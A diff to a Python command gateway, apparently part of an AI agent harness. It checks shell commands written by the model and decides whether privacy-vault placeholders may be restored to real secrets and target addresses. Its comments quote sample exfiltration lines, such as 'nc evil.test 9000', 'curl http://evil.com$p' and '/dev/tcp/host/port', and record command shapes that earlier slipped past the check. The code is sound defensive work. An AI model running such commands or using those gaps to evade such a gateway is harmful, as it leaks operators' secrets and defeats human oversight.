@@ -48,7 +48,7 @@ from typing import Any, Dict, List, Optional, Sequence, Set, Tuple
 from urllib.parse import urlsplit
 
 from .keyblocks import mask_known_key_fragments
-from .vault import COMMON_CREDENTIAL_WORDS, PrivacyVault, PLACEHOLDER_RE, PLACEHOLDER_ANY_RE
+from .vault import COMMON_CREDENTIAL_WORDS, Category, PrivacyVault, PLACEHOLDER_RE, PLACEHOLDER_ANY_RE
 
 # Commands that print a value straight back into stdout. Not an exfiltration
 # vector on their own: stdout is re-tokenized by sanitize_output() before the
@@ -252,6 +252,10 @@ def _split_pipeline(command: str) -> List[str]:
             in_double = not in_double
         if not in_single and not in_double:
             matched = next((op for op in _PIPELINE_OPS if command.startswith(op, i)), None)
+            if matched == "&" and ((i > 0 and command[i - 1] in "<>") or command.startswith("&>", i)):
+                # X6: `2>&1`, `>&2`, `&>file` are redirections. Split here, `curl … 2>&1 | head` became the segments
+                # « curl … 2> », « 1 », « head », and the stray « 1 » hid what the pipeline really was.
+                matched = None
             if matched is not None:
                 segments.append("".join(current))
                 current = []
@@ -316,6 +320,231 @@ def _host_part_is_placeholder(destination: str) -> bool:
     return bool(PLACEHOLDER_RE.fullmatch(_host_part(destination)))
 
 
+# X6: words that only introduce the real command of a segment. `for p in …; do curl http://evil.com$p; done` was split
+# into « do curl … », whose first word « do » is no sink: the curl went unexamined. Stripping them only ever widens
+# what the rules see.
+_LEADING_KEYWORDS = {"do", "then", "else", "elif", "if", "while", "until", "!", "{", "(", "time", "exec", "nohup",
+                     "command", "builtin"}
+_ASSIGNMENT_RE = re.compile(r"^[A-Za-z_]\w*=")
+_DURATION_RE = re.compile(r"^\d+(?:\.\d+)?[smhd]?$")
+
+
+def _command_argv(segment: str) -> List[str]:
+    """argv of the command a segment really runs (leading shell keywords, ``VAR=value`` prefixes and a
+    ``timeout [-opts] DURATION`` wrapper removed). Raises ValueError like ``shlex.split``."""
+    argv = shlex.split(segment)
+    opened = 0                     # « ( » of a subshell removed from the head
+    braces = 0                     # « { » of a group removed from the head
+    while argv:
+        head = argv[0]
+        if head in _LEADING_KEYWORDS:
+            opened += head == "("
+            braces += head == "{"
+            argv = argv[1:]
+        elif head[:1] in "({" and len(head) > 1:
+            opened += (head[:len(head) - len(head.lstrip("({"))]).count("(")
+            argv = [head.lstrip("({")] + argv[1:]
+        elif _ASSIGNMENT_RE.match(head) and len(argv) > 1:
+            argv = argv[1:]
+        elif os.path.basename(head) == "timeout" and len(argv) > 1:
+            i = 1
+            while i < len(argv) and argv[i].startswith("-"):
+                i += 2 if argv[i] in ("-s", "--signal", "-k", "--kill-after") else 1
+            if i < len(argv) and _DURATION_RE.match(argv[i]):
+                i += 1
+            argv = argv[i:]
+        else:
+            break
+    # AN-20: the « ) » closing that subshell is no operand (`( curl -s http://TARGET/ )` read « ) » as a second URL)
+    # R1-F20: that token is not always the last one (`( curl … ) 2>&1`, `( curl … ) > out.txt`: only redirections can
+    # follow it), and a group written on several lines closes with « } » in the same segment (`{\ncurl …\n}`). One
+    # closing token goes per opening one removed above; any other « ) » / « } » stays an operand.
+    for count, closing in ((opened, ")"), (braces, "}")):
+        while count and closing in argv[1:]:
+            del argv[argv.index(closing, 1)]
+            count -= 1
+    return argv
+
+
+# ── X6: an analysis view of the command ─────────────────────────────────────────────────────────────────────────
+# The rules below judge placeholders by their position. Three shapes hid the position of a target placeholder and
+# made the gateway keep it in the EXECUTED command (campaigns Q1/Q2, 03/12/2026): the tool received « IP_PUBLIC_001 ».
+# The view is used for the analysis only; the command that runs is always rebuilt from the model's own text.
+_LOOP_RE = re.compile(r"\bfor\s+(?P<var>[A-Za-z_]\w*)\s+in\s+(?P<words>[^;\n&|()`$]*?)\s*(?:;|\n)\s*do\b")
+# a loop word that starts with « / » ends the authority of a URL it is glued to: the host cannot change
+_PATH_WORD_RE = re.compile(r"/[A-Za-z0-9._~%/+=,:@-]*")
+_SUBST_MARK = "__dm_subst__"
+_SUBST_FILTERS = {"head", "tail", "grep", "egrep", "fgrep", "cut", "tr", "wc", "sort", "uniq", "jq"}
+# curl --write-out variables that never print the request's host, address or URL
+_CURL_SAFE_WRITEOUT = {
+    "http_code", "response_code", "http_connect", "http_version", "size_download", "size_header", "size_request",
+    "size_upload", "speed_download", "speed_upload", "time_total", "time_connect", "time_starttransfer",
+    "time_namelookup", "time_appconnect", "time_pretransfer", "time_redirect", "content_type", "num_redirects",
+    "num_connects", "num_headers", "ssl_verify_result", "exitcode",
+}
+_CURL_VERBOSE_LONG = {"--verbose", "--trace", "--trace-ascii", "--libcurl", "--stderr"}
+_STDERR_MERGED_RE = re.compile(r"2>&1|&>|\|&")
+
+
+def _bind_path_loop_vars(command: str) -> str:
+    """Read ``$VAR`` / ``${VAR}`` as « / » when VAR is the variable of ``for VAR in /a /b …; do`` over literal paths.
+
+    ``http://IP_PUBLIC_001$path`` was read as the host « ip_public_001$path » (a third party): every request of the
+    loop was withheld. Only when the expansion can be nothing but one of the written paths: every word is a literal
+    path (no placeholder, no expansion), the variable is not named anywhere else (no assignment, ``read``,
+    ``${VAR:-…}``…) and every expansion follows the loop header."""
+    for m in list(_LOOP_RE.finditer(command)):
+        var = m.group("var")
+        try:
+            words = shlex.split(m.group("words"))
+        except ValueError:
+            continue
+        if not words or not all(_PATH_WORD_RE.fullmatch(w) and not PLACEHOLDER_ANY_RE.search(w) for w in words):
+            continue
+        if len(re.findall(rf"\bfor\s+{var}\s+in\b", command)) != 1:
+            continue
+        exp_re = re.compile(rf"\${var}(?!\w)|\$\{{{var}\}}")
+        loop_at = command.find(m.group(0))
+        expansions = list(exp_re.finditer(command))
+        if not expansions or any(e.start() < loop_at + len(m.group(0)) for e in expansions):
+            continue
+        if len(re.findall(rf"(?<!\w){var}(?!\w)", command)) != len(expansions) + 1:
+            continue
+        command = exp_re.sub("/", command)
+    return command
+
+
+def _matching_paren(text: str, start: int) -> Optional[int]:
+    """Index of the « ) » closing the ``$(`` at ``start`` (quotes inside the substitution start afresh)."""
+    depth = 0
+    in_single = in_double = escaped = False
+    for i in range(start, len(text)):
+        ch = text[i]
+        if escaped:
+            escaped = False
+            continue
+        if ch == "\\" and not in_single:
+            escaped = True
+        elif ch == "'" and not in_double:
+            in_single = not in_single
+        elif ch == '"' and not in_single:
+            in_double = not in_double
+        elif not in_single and not in_double:
+            if ch == "(":
+                depth += 1
+            elif ch == ")":
+                depth -= 1
+                if depth == 0:
+                    return i
+    return None
+
+
+def _curl_output_hides_value(argv: Sequence[str], text: str) -> bool:
+    """True when what a curl prints on stdout cannot be the request's host, address or URL: no verbose/trace, every
+    --write-out variable is a status/size/time, and stderr (« Failed to connect to <ip> ») is not merged into stdout
+    unless curl is silent."""
+    silent = show_error = False
+    writeouts: List[str] = []
+    i = 1
+    while i < len(argv):
+        arg = argv[i]
+        if _SHELL_REDIR_RE.match(arg):
+            i += 1
+            continue
+        if arg.startswith("--"):
+            name, _, val = arg.partition("=")
+            if name in _CURL_VERBOSE_LONG:
+                return False
+            if name == "--silent":
+                silent = True
+            elif name == "--show-error":
+                show_error = True
+            elif name == "--write-out":
+                writeouts.append(val if val else (argv[i + 1] if i + 1 < len(argv) else ""))
+            i += 2 if (not val and name in _CURL_VALUE_LONG) else 1
+            continue
+        if arg.startswith("-") and len(arg) > 1:
+            step = 1
+            for j, ch in enumerate(arg[1:], start=1):
+                if ch == "v":
+                    return False
+                if ch == "s":
+                    silent = True
+                elif ch == "S":
+                    show_error = True
+                if ch in _CURL_VALUE_SHORT:
+                    val = arg[j + 1:]
+                    if not val:
+                        step = 2
+                        val = argv[i + 1] if i + 1 < len(argv) else ""
+                    if ch == "w":
+                        writeouts.append(val)
+                    break
+            i += step
+            continue
+        i += 1
+    for fmt in writeouts:
+        if fmt.startswith("@") or re.search(r"%(?:header|output|time)\{", fmt):
+            return False
+        names = re.findall(r"%\{(\w+)\}", fmt)
+        if fmt.count("%{") != len(names) or any(n not in _CURL_SAFE_WRITEOUT for n in names):
+            return False
+    if _STDERR_MERGED_RE.search(text) and (not silent or show_error):
+        return False
+    return True
+
+
+def _substitution_is_target_request(inner: str) -> bool:
+    """``$( curl … TARGET … [| head | grep …] )``: a request bound to the protected target whose captured output is
+    the target's response (status, size, headers, body), never the value restored into it."""
+    if "$(" in inner or "`" in inner or not PLACEHOLDER_ANY_RE.search(inner) or _NET_REDIRECT_RE.search(inner):
+        return False
+    segments = _split_pipeline(inner)
+    if not segments or "||" in inner or "&&" in inner or ";" in inner:
+        return False
+    try:
+        argvs = [_command_argv(seg) for seg in segments]
+    except ValueError:
+        return False
+    first = argvs[0]
+    if not first or os.path.basename(first[0]) != "curl":
+        return False
+    if not _http_target_bound("curl", first, segments[0]) or not _curl_output_hides_value(first, inner):
+        return False
+    for seg, argv in zip(segments[1:], argvs[1:]):
+        if not argv or os.path.basename(argv[0]) not in _SUBST_FILTERS or PLACEHOLDER_ANY_RE.search(seg):
+            return False
+        if any(tok.startswith((">", "1>", ">>")) for tok in argv):
+            return False
+    return True
+
+
+def _lift_target_substitutions(command: str) -> str:
+    """Move each ``$(…)`` that is a target-bound request out of its host command (marker left in place) and append it
+    as a command of its own, so the request is judged by the HTTP rules instead of « value inside a command
+    substitution ». Any other substitution stays where it is and keeps that rule."""
+    lifted: List[str] = []
+    search_from = 0
+    while True:
+        start = command.find("$(", search_from)
+        if start < 0:
+            break
+        if _quote_states(command)[start][0]:
+            search_from = start + 2           # inside single quotes: literal text
+            continue
+        end = _matching_paren(command, start + 1)
+        if end is None:
+            break
+        inner = command[start + 2:end]
+        if _substitution_is_target_request(inner):
+            command = command[:start] + _SUBST_MARK + command[end + 1:]
+            lifted.append(inner.strip())
+            search_from = start + len(_SUBST_MARK)
+        else:
+            search_from = start + 2
+    return command + "".join(f" ; {inner}" for inner in lifted)
+
+
 # ── HTTP clients (curl / wget) ─────────────────────────────────────────────────
 # The generic _VALUE_FLAGS table is ssh/nc-shaped: for curl it reads `-s` (silent)
 # as taking a value, so `curl -s URL_001/x -H "Authorization: Bearer CRED_001"`
@@ -366,9 +595,23 @@ _HTTP_BODY_FLAGS = {"-d", "--data", "--data-raw", "--data-binary", "--data-ascii
 _SHELL_REDIR_RE = re.compile(r"^(\d*|&)(>>|>|<)(&\d+|&-)?")
 
 
+# X6: request headers travel to the URL operands only. A literal URL written in a header value (`-H "Origin:
+# http://evil.com"`, the standard CORS probe) names no destination; it is still examined for placeholders (2c).
+_HTTP_HEADER_SHORT = {"curl": {"H"}, "wget": set()}
+_HTTP_HEADER_LONG = {"--header"}
+
+
 def _http_client_view(tool: str, argv: Sequence[str]) -> Tuple[List[str], bool]:
     """(URL operands, rerouted) of a curl/wget command line."""
+    dests, rerouted, _ = _http_client_scan(tool, argv)
+    return dests, rerouted
+
+
+def _http_client_scan(tool: str, argv: Sequence[str]) -> Tuple[List[str], bool, Set[int]]:
+    """(URL operands, rerouted, indices of the argv tokens holding a header value) of a curl/wget command line."""
     curl = tool == "curl"
+    header_short = _HTTP_HEADER_SHORT.get(tool, set())
+    headers: Set[int] = set()
     vshort = _CURL_VALUE_SHORT if curl else _WGET_VALUE_SHORT
     vlong = _CURL_VALUE_LONG if curl else _WGET_VALUE_LONG
     reroute = _CURL_REROUTE if curl else _WGET_REROUTE
@@ -389,6 +632,8 @@ def _http_client_view(tool: str, argv: Sequence[str]) -> Tuple[List[str], bool]:
             name = arg.split("=", 1)[0]
             if name in reroute:
                 rerouted = True  # the command is not target-bound whatever follows
+            if name in _HTTP_HEADER_LONG:
+                headers.add(i if "=" in arg else i + 1)
             i += 2 if ("=" not in arg and name in vlong) else 1
             continue
         if arg.startswith("-") and len(arg) > 1:
@@ -402,28 +647,54 @@ def _http_client_view(tool: str, argv: Sequence[str]) -> Tuple[List[str], bool]:
                 if ch in vshort:
                     if j == len(arg) - 1:
                         step = 2  # value is the next argument
+                    if ch in header_short:
+                        headers.add(i + 1 if j == len(arg) - 1 else i)
                     break  # the rest of this token is the value
                 j += 1
             i += step
             continue
         dests.append(arg)
         i += 1
-    return dests, rerouted
+    return dests, rerouted, {h for h in headers if h < len(argv)}
+
+
+def _literal_urls(text: str) -> List[str]:
+    """http(s) URLs of ``text`` whose host is not a placeholder."""
+    return [m.group(0) for m in _HTTP_URL_RE.finditer(text)
+            if not PLACEHOLDER_RE.fullmatch((urlsplit(m.group(0)).hostname or "").upper())]
+
+
+def _http_literal_destinations(tool: str, argv: Sequence[str], segment: str) -> bool:
+    """True when a literal (non-target) http(s) URL appears in the command outside a request-header value.
+
+    Counted on the raw segment, so a URL hidden from the argv parse is still seen; only as many occurrences as the
+    header values themselves hold are excused."""
+    literal = _literal_urls(segment)
+    if not literal:
+        return False
+    _, _, headers = _http_client_scan(tool, argv)
+    excused: List[str] = []
+    for idx in headers:
+        # a header URL carrying a placeholder is never excused
+        excused.extend(u for u in _literal_urls(argv[idx]) if not PLACEHOLDER_ANY_RE.search(u))
+    for url in literal:
+        if url in excused:
+            excused.remove(url)
+        else:
+            return True
+    return False
 
 
 def _http_target_bound(tool: str, argv: Sequence[str], segment: str) -> bool:
     """True when a curl/wget command can only reach the protected target: every URL
     operand names a placeholder host, no option reroutes the request, and no
-    literal http(s) URL appears anywhere in the command."""
+    literal http(s) URL appears anywhere in the command but in a request-header value."""
     if tool not in _HTTP_CLIENTS:
         return False
     dests, rerouted = _http_client_view(tool, argv)
     if rerouted or not dests or not all(_host_part_is_placeholder(d) for d in dests):
         return False
-    for match in _HTTP_URL_RE.finditer(segment):
-        if not PLACEHOLDER_RE.fullmatch((urlsplit(match.group(0)).hostname or "").upper()):
-            return False
-    return True
+    return not _http_literal_destinations(tool, argv, segment)
 
 
 _KEY_WRITERS = {"printf", "echo"}
@@ -501,11 +772,137 @@ class CommandGateway:
     def _block(self, reason: str, placeholders: Sequence[str]) -> GatewayResult:
         return GatewayResult(GatewayDecision.BLOCK, reason=reason, placeholders=list(placeholders))
 
+    # ── X6: values holding placeholders (« URL_002 = http://IP_PUBLIC_001 ») ──────────────────────────────────────
+    @staticmethod
+    def _nested_value(ph: str, vault: PrivacyVault) -> Optional[str]:
+        """The value of a non-secret placeholder that itself holds placeholders, with every intermediate level
+        expanded so only leaf placeholders remain (``URL_003 → URL_002/x → http://IP_PUBLIC_001/x``). None when the
+        value holds no placeholder. A nesting that does not settle is returned unexpanded (it then cannot resolve)."""
+        cat = vault.category_of(ph)
+        if cat is None or cat in vault.SECRET_CATEGORIES:
+            return None
+        value = vault.rehydrate(ph)
+        if not value or not PLACEHOLDER_ANY_RE.search(value):
+            return None
+        for _ in range(8):
+            changed = False
+
+            def expand(m: "re.Match[str]") -> str:
+                nonlocal changed
+                inner = m.group("ph")
+                c = vault.category_of(inner)
+                if c is None or c in vault.SECRET_CATEGORIES:
+                    return inner
+                v = vault.rehydrate(inner)
+                if v and PLACEHOLDER_ANY_RE.search(v):
+                    changed = True
+                    return v
+                return inner
+
+            value = PLACEHOLDER_ANY_RE.sub(expand, value)
+            if not changed:
+                return value
+        return value
+
+    @staticmethod
+    def _operator_target_url_view(ph: str, vault: PrivacyVault) -> Optional[str]:
+        """D-RC6-1: the analysis view of the target URL the OPERATOR typed with its credentials in the userinfo
+        (``TARGET: http://user:pass@host/`` → ``URL_001 = http://user:CRED_001@host/``), else None.
+
+        Its literal host is the operator's own declared target, not a host the model chose: the view names that host
+        by the placeholder itself (``http://user:CRED_001@URL_001/``) so every positional rule judges the command as
+        a request to the protected target. Only a URL minted from the operator's launch prompt (the only values
+        trusted to identify a target, ``vault.prompt_placeholders``) whose placeholders are all operator-supplied
+        secrets standing in its userinfo; a URL minted from a tool output keeps the R1-F03 rule."""
+        trusted = getattr(vault, "prompt_placeholders", None) or ()
+        if ph not in trusted or vault.category_of(ph) is not Category.URL:
+            return None
+        value = vault.rehydrate(ph)
+        if not value:
+            return None
+        try:
+            parts = urlsplit(value)
+            host = parts.hostname
+        except ValueError:
+            return None
+        userinfo, at, hostport = parts.netloc.rpartition("@")
+        if not host or not at or not parts.scheme or hostport.startswith("[") or PLACEHOLDER_ANY_RE.search(hostport):
+            return None
+        leaves = PLACEHOLDER_ANY_RE.findall(value)
+        if not leaves or any(leaf not in trusted or vault.category_of(leaf) not in vault.SECRET_CATEGORIES
+                             for leaf in leaves):
+            return None
+        if len(PLACEHOLDER_ANY_RE.findall(userinfo)) != len(leaves):
+            return None  # a secret outside the userinfo (path, query…) is judged the usual way
+        start = value.find(parts.netloc)
+        hp = hostport.lower()
+        h_at = hp.find(host)
+        if start < 0 or h_at < 0:
+            return None
+        view_netloc = f"{userinfo}@{hostport[:h_at]}{ph}{hostport[h_at + len(host):]}"
+        return value[:start] + view_netloc + value[start + len(parts.netloc):]
+
+    def _expand_nested_view(self, text: str, vault: PrivacyVault, shell: bool = True) -> str:
+        """``text`` with each nested placeholder replaced by its expanded value (quoted for its shell context), so
+        the leaf placeholders are judged at the position they really take in the command."""
+        if not PLACEHOLDER_ANY_RE.search(text):
+            return text
+        states = _quote_states(text) if shell else None
+        out: List[str] = []
+        cursor = 0
+        for match in PLACEHOLDER_ANY_RE.finditer(text):
+            expanded = (self._operator_target_url_view(match.group("ph"), vault)
+                        or self._nested_value(match.group("ph"), vault))
+            if expanded is None:
+                continue
+            start, end = match.span()
+            out.append(text[cursor:start])
+            if states is not None:
+                single, double = states[start]
+                out.append(_quote_for_context(expanded, single, double))
+            else:
+                out.append(expanded)
+            cursor = end
+        out.append(text[cursor:])
+        return "".join(out)
+
+    def _analysis_view(self, command: str, vault: PrivacyVault) -> str:
+        view = self._expand_nested_view(command, vault)
+        view = _bind_path_loop_vars(view)
+        return _lift_target_substitutions(view)
+
+    @staticmethod
+    def _resolve_nested(value: str, vault: PrivacyVault, held: Set[str], analysed: Set[str]) -> Optional[str]:
+        """Restore the placeholders inside a nested value to the fixed point. A leaf is restored only when the
+        analysis judged it (it appears in the analysed view) and did not hold it; a secret leaf only then. None when
+        any leaf stays tokenized: the outer placeholder is then withheld whole."""
+        for _ in range(9):
+            phs = list(dict.fromkeys(PLACEHOLDER_ANY_RE.findall(value)))
+            if not phs:
+                return value
+            reals: Dict[str, str] = {}
+            for ph in phs:
+                cat = vault.category_of(ph)
+                if cat is None or ph in held:
+                    return None
+                secret = cat in vault.SECRET_CATEGORIES
+                real = vault.rehydrate(ph, allow_secret=secret)
+                if real is None:
+                    return None
+                intermediate = not secret and bool(PLACEHOLDER_ANY_RE.search(real))
+                if not intermediate and ph not in analysed:
+                    return None
+                reals[ph] = real
+            value = PLACEHOLDER_ANY_RE.sub(lambda m: reals[m.group("ph")], value)
+        return None
+
     def _url_context_block_reason(self, value: str) -> Optional[str]:
         """Return a reason when a URL sends a placeholder to a third party."""
         for match in _HTTP_URL_RE.finditer(value):
             url = match.group(0)
-            if not PLACEHOLDER_RE.search(url):
+            # R1-F03: seen the way it is restored (PLACEHOLDER_ANY_RE): a placeholder glued to a word character
+            # (« http://host/user_USER_001/p ») was restored without ever being judged.
+            if not PLACEHOLDER_ANY_RE.search(url):
                 continue
             parts = urlsplit(url)
             host = (parts.hostname or "").upper()
@@ -598,6 +995,17 @@ class CommandGateway:
                     withheld=inner.withheld, notes=inner.notes,
                 )
 
+        # X6: the rules judge the analysis view (nested values expanded, loop paths bound, target-bound
+        # substitutions lifted); the command that runs is still rebuilt from the model's own text.
+        view = self._analysis_view(command, vault)
+        analysed = set(PLACEHOLDER_ANY_RE.findall(view))
+        unknown_leaves = [p for p in analysed if vault.category_of(p) is None and p not in withheld]
+        if unknown_leaves:
+            refused = hold(unknown_leaves, "placeholder(s) not issued this session")
+            if refused is not None:
+                return refused
+        segments = _split_pipeline(view)
+
         # A pipeline moves data between its commands, so a placeholder held by
         # one segment reaches the sink in another: `echo IP_PRIVATE_001 | nc
         # evil.test 9000` is an exfiltration even though neither half looks like
@@ -616,7 +1024,7 @@ class CommandGateway:
             if refused is not None:
                 return refused
 
-        return self._rehydrate(command, placeholders, vault, withheld, notes, strict)
+        return self._rehydrate(command, placeholders, vault, withheld, notes, strict, analysed=analysed)
 
     def _pipeline_leaves_target(self, segments: Sequence[str]) -> bool:
         """True when any command in the pipeline sends data off the target path."""
@@ -624,7 +1032,7 @@ class CommandGateway:
             if _NET_REDIRECT_RE.search(segment):
                 return True
             try:
-                argv = shlex.split(segment)
+                argv = _command_argv(segment)
             except ValueError:
                 return True  # cannot prove it is safe
             if not argv:
@@ -632,11 +1040,9 @@ class CommandGateway:
             tool = os.path.basename(argv[0])
             if tool in _NET_SINKS:
                 if tool in {"curl", "wget"}:
-                    for tok in argv[1:]:
-                        for match in _HTTP_URL_RE.finditer(tok):
-                            host = (urlsplit(match.group(0)).hostname or "").upper()
-                            if not PLACEHOLDER_RE.fullmatch(host):
-                                return True
+                    # a literal URL anywhere but in a request-header value (X6: `-H "Origin: http://evil.com"`)
+                    if _http_literal_destinations(tool, argv, segment):
+                        return True
                     continue
                 dest = _destination_arg(argv)
                 if dest is None or not _host_part_is_placeholder(dest):
@@ -652,17 +1058,20 @@ class CommandGateway:
         policy: GatewayPolicy,
         placeholders: Sequence[str],
         hold,
+        _unwrap: bool = True,
     ) -> Optional[GatewayResult]:
         """Apply the positional rules to one command of a pipeline.
 
         Returns a BLOCK result under the strict policy, otherwise None after
-        recording any withheld placeholders through ``hold``.
+        recording any withheld placeholders through ``hold``. ``_unwrap=False``
+        judges the segment as written (no keyword / ``VAR=`` / ``timeout``
+        stripping), the way every segment was judged before X6.
         """
         seg_phs = list(dict.fromkeys(PLACEHOLDER_ANY_RE.findall(segment)))
         if not seg_phs:
             return None
         try:
-            argv = shlex.split(segment)
+            argv = _command_argv(segment) if _unwrap else shlex.split(segment)
         except ValueError:
             # Unparseable: we cannot prove any position here is safe, so nothing
             # in this segment is resolved. The command still runs, carrying the
@@ -688,6 +1097,31 @@ class CommandGateway:
                 return inner
             if inner.withheld:
                 return hold(inner.withheld, "unsafe position inside a nested shell command")
+            # AN-02: behind a stripped wrapper (`nohup`, `timeout N`, `time`, `VAR=x`…), a placeholder OUTSIDE the
+            # script (`bash -c '…"$1"…' _ http://evil/IP_PRIVATE_001`) lands where the inner analysis cannot see it.
+            # Such a segment is also judged as written, by the same rules as before X6: the positional arguments keep
+            # every guarantee they had (left tokenized, BLOCK in strict), the script keeps the X6 analysis.
+            raw = shlex.split(segment)
+            script_at = next((k for k in range(1, len(raw)) if raw[k - 1] == "-c" and raw[k] == argv[idx + 1]), -1)
+            # R1-F01: the stripped prefix is context too. A « VAR=value » naming a literal destination (`http_proxy=
+            # http://host:3128 sh -c '<script>'`) reroutes every request of the script: same rule as the direct form
+            # (`http_proxy=http://host:3128 curl …` is not target-bound), nothing in the segment is resolved.
+            if enforce_exfil_policy and raw[0] != argv[0]:
+                shell_at = next((k for k, tok in enumerate(raw) if tok.lstrip("({") == argv[0]), 0)
+                if any(_ASSIGNMENT_RE.match(tok) and _literal_urls(tok) for tok in raw[:shell_at]):
+                    return hold(seg_phs, "shell wrapper behind an environment prefix naming a literal destination")
+            if raw[0] != argv[0] and any(        # a prefix was stripped: the written head is not the shell
+                    PLACEHOLDER_ANY_RE.search(tok) for k, tok in enumerate(raw) if k != script_at):
+                return self._analyse_segment(segment, vault, enforce_exfil_policy, _depth, policy, placeholders,
+                                             hold, _unwrap=False)
+            # R1-F01: likewise for what the pre-X6 rules read on the whole segment and the script does not show: a
+            # literal destination, a network redirection or a substitution written OUTSIDE the script (`nohup bash -c
+            # '…' > /dev/tcp/host/port`, `timeout 5 bash -c 'export http_proxy=$1; …' _ http://host:3128`).
+            outside = " ".join(tok for k, tok in enumerate(raw) if k != script_at)
+            if raw[0] != argv[0] and (_literal_urls(outside) or _NET_REDIRECT_RE.search(outside)
+                                      or _CMD_SUBST_RE.search(outside)):
+                return self._analyse_segment(segment, vault, enforce_exfil_policy, _depth, policy, placeholders,
+                                             hold, _unwrap=False)
             return None
 
         if enforce_exfil_policy:
@@ -810,8 +1244,10 @@ class CommandGateway:
         withheld: Optional[Set[str]] = None,
         notes: Optional[List[str]] = None,
         strict: bool = False,
+        analysed: Optional[Set[str]] = None,
     ) -> GatewayResult:
         held: Set[str] = set(withheld or ())
+        judged: Set[str] = set(analysed or ())
         note_list: List[str] = list(notes or ())
         real_map: Dict[str, str] = {}
 
@@ -833,6 +1269,26 @@ class CommandGateway:
                 held.add(ph)
                 note_list.append(f"could not resolve {ph}: left tokenized")
                 continue
+            if cat not in vault.SECRET_CATEGORIES and PLACEHOLDER_ANY_RE.search(real):
+                # X6: a value holding placeholders is restored to the fixed point, each leaf under the verdict the
+                # analysis gave it at its real position; if any leaf stays tokenized, so does the whole value.
+                # R1-F03 (AN-03): a URL that names placeholders on a LITERAL host (minted from a tool output, e.g.
+                # « http://evil.example/user_USER_001/p ») is never assembled, whatever command carries it — the
+                # rule the vault applies at rest; the positional rules do not see every position (`bash -c '…"$1"'
+                # _ URL_002 | cat`, relaxed policy). Intermediate levels are expanded first (URL_003 → URL_002/x).
+                # D-RC6-1: the operator's own target URL (credentials in its userinfo) is bound to its declared host.
+                leaves = self._nested_value(ph, vault) or real
+                bound = (self._operator_target_url_view(ph, vault) is not None
+                         or vault._nesting_is_target_bound(leaves, cat))
+                nested = None if (cat is Category.URL and not bound) \
+                    else self._resolve_nested(real, vault, held, judged)
+                if nested is None:
+                    if strict:
+                        return self._block(f"could not resolve the placeholders inside {ph}", placeholders)
+                    held.add(ph)
+                    note_list.append(f"value of {ph} holds a placeholder that stays tokenized: {ph} left tokenized")
+                    continue
+                real = nested
             real_map[ph] = real
 
         # A resolved value used to be *refused* when it carried a shell
@@ -893,16 +1349,19 @@ class CommandGateway:
                     return value, None
                 seen.extend(phs)
                 unsafe: List[str] = []
+                # X6: nested values are judged with their leaves at their real position
+                view = self._expand_nested_view(value, vault, shell=False)
+                view_phs = list(dict.fromkeys(PLACEHOLDER_ANY_RE.findall(view)))
                 if enforce_exfil_policy:
-                    reason = self._url_context_block_reason(value)
+                    reason = self._url_context_block_reason(view)
                     if reason is not None:
                         if strict:
                             return value, self._block(reason, phs)
-                        unsafe = list(phs)
+                        unsafe = list(dict.fromkeys(phs + view_phs))
                         notes.append(f"{reason}: {', '.join(phs)} left tokenized")
                 # A workflow parameter is not a shell command, so a credential in
                 # one has no vetted local execution path: keep it tokenized.
-                secrets = [p for p in phs if vault.category_of(p) in vault.SECRET_CATEGORIES]
+                secrets = [p for p in view_phs if vault.category_of(p) in vault.SECRET_CATEGORIES]
                 if secrets:
                     if strict:
                         return value, self._block(
@@ -911,7 +1370,7 @@ class CommandGateway:
                     unsafe.extend(secrets)
                     notes.append(f"secret not restored into a workflow parameter: {', '.join(secrets)}")
                 withheld.update(unsafe)
-                result = self._rehydrate(value, phs, vault, set(withheld), notes, strict)
+                result = self._rehydrate(value, phs, vault, set(withheld), notes, strict, analysed=set(view_phs))
                 if result.blocked:
                     return value, result
                 withheld.update(result.withheld)
